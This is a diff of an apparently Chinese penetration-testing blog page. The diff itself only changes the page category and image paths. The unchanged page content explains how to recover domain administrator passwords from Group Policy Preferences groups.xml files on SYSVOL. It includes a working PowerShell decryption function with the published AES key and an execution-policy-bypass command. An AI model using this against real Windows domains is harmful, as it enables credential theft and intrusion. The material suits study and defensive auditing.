@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,域渗透,域渗透," />
+    <meta name="keywords" content="域渗透,域渗透," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
-            内网渗透
+          <a href="/categories/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+            域渗透
           </a>
       </span>
     
@@ -255,16 +255,16 @@
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">\\&lt;DOMAIN&gt;\SYSVOL\&lt;DOMAIN&gt;\</span><br><span class="line">如域wtf.com：</span><br><span class="line">那么这个路径就是：\\wtf.com\sysvol\wtf.com\</span><br><span class="line">也可以通过访问域控主机的形式去访问：\\域控ip\sysvol\wtf.com\</span><br><span class="line">该目录存放保存着组策略相关数据，包含登录脚本配置文件等，在域内的主机都可以访问</span><br></pre></td></tr></table></figure>
 
 <p>如果域控创建了一个组策略(Group Policy Preferences)配置组策略批量修改用户本地管理员密码(即批量修改域内主机管理员密码)<br>创建过程不详述，当创建完后组策略会生成一个唯一ID</p>
-<p><img src="/images/notes/063/image-20220814231729000.png" alt="image-20220814231729000"></p>
+<p><img src="/images/notes/061/image-20220814231729000.png" alt="image-20220814231729000"></p>
 <p>域内主机访问sysvol目录下的路径，如下路径，存在一个groups.xml 文件</p>
-<p><img src="/images/notes/063/image-20220814231729001.jpg" alt="image-20220814231729001"></p>
+<p><img src="/images/notes/061/image-20220814231729001.jpg" alt="image-20220814231729001"></p>
 <p>groups.xml 文件内容，cpassword 字段值就是要修改的密码，该密码经过AES加密后存储。cpassword 字段存在的前提是，在创建组策略的时候输入了密码。</p>
-<p><img src="/images/notes/063/image-20220814231729002.png" alt="image-20220814231729002"></p>
+<p><img src="/images/notes/061/image-20220814231729002.png" alt="image-20220814231729002"></p>
 <p>由于微软选择公开了该AES 256加密的私钥，可以进行解密<br>利用该ps1脚本进行解密：<br>powershell -executionpolicy bypass -file xxx.ps1</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br></pre></td><td class="code"><pre><span class="line">function Get-DecryptedCpassword &#123;</span><br><span class="line">    [CmdletBinding()]</span><br><span class="line">    Param (</span><br><span class="line">        [string] $Cpassword </span><br><span class="line">    )</span><br><span class="line"></span><br><span class="line">    try &#123;</span><br><span class="line">        #Append appropriate padding based on string length  </span><br><span class="line">        $Mod = ($Cpassword.length % 4)</span><br><span class="line">        </span><br><span class="line">        switch ($Mod) &#123;</span><br><span class="line">        &#x27;1&#x27; &#123;$Cpassword = $Cpassword.Substring(0,$Cpassword.Length -1)&#125;</span><br><span class="line">        &#x27;2&#x27; &#123;$Cpassword += (&#x27;=&#x27; * (4 - $Mod))&#125;</span><br><span class="line">        &#x27;3&#x27; &#123;$Cpassword += (&#x27;=&#x27; * (4 - $Mod))&#125;</span><br><span class="line">        &#125;</span><br><span class="line"></span><br><span class="line">        $Base64Decoded = [Convert]::FromBase64String($Cpassword)</span><br><span class="line">        </span><br><span class="line">        #Create a new AES .NET Crypto Object</span><br><span class="line">        $AesObject = New-Object System.Security.Cryptography.AesCryptoServiceProvider</span><br><span class="line">        [Byte[]] $AesKey = @(0x4e,0x99,0x06,0xe8,0xfc,0xb6,0x6c,0xc9,0xfa,0xf4,0x93,0x10,0x62,0x0f,0xfe,0xe8,</span><br><span class="line">                             0xf4,0x96,0xe8,0x06,0xcc,0x05,0x79,0x90,0x20,0x9b,0x09,0xa4,0x33,0xb6,0x6c,0x1b)</span><br><span class="line">        </span><br><span class="line">        #Set IV to all nulls to prevent dynamic generation of IV value</span><br><span class="line">        $AesIV = New-Object Byte[]($AesObject.IV.Length) </span><br><span class="line">        $AesObject.IV = $AesIV</span><br><span class="line">        $AesObject.Key = $AesKey</span><br><span class="line">        $DecryptorObject = $AesObject.CreateDecryptor() </span><br><span class="line">        [Byte[]] $OutBlock = $DecryptorObject.TransformFinalBlock($Base64Decoded, 0, $Base64Decoded.length)</span><br><span class="line">        </span><br><span class="line">        return [System.Text.UnicodeEncoding]::Unicode.GetString($OutBlock)</span><br><span class="line">    &#125; </span><br><span class="line">    </span><br><span class="line">    catch &#123;Write-Error $Error[0]&#125;</span><br><span class="line">&#125;  </span><br><span class="line">//该字段是密文</span><br><span class="line">Get-DecryptedCpassword &quot;KBVE5PBLWO36y/kLQISZxSMbM3doXoiH+d9dtECzKVE&quot;</span><br></pre></td></tr></table></figure>
 
 <p>解密</p>
-<p><img src="/images/notes/063/image-20220814231729003.png" alt="image-20220814231729003"></p>
+<p><img src="/images/notes/061/image-20220814231729003.png" alt="image-20220814231729003"></p>
 <p>（PS：来自三好学生）</p>
 
     </div>
